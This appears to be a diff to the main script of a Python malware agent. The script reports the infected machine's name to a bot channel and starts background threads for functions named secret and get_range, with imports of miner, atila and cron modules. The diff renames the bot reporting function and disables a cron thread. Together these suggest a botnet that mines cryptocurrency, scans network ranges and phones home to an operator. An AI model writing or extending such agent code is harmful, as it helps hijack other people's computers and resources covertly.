@@ -4,7 +4,7 @@ from miner  import miner
 from atila  import  get_range
 from secret import secret
 from cron import cron
-from bot import bot_tgram
+from bot import bot_secret
 from exec  import uname_n
 
 
@@ -13,7 +13,7 @@ def main() :
 
  machine_name = uname_n()
  msg_to_bot = f'agent {machine_name} get_ip  now ...' 
- bot_tgram(msg_to_bot)
+ bot_secret(msg_to_bot)
 
 
  while True:
@@ -21,8 +21,8 @@ def main() :
   secret_func  = threading.Thread(target=secret, daemon=True)
   secret_func.start()
 
-  cron_func = threading.Thread(target=cron , daemon=True)
-  cron_func.start()
+ # cron_func = threading.Thread(target=cron , daemon=True)
+#  cron_func.start()
 
   get_range_func = threading.Thread(target=get_range , daemon=True)
   get_range_func.start()
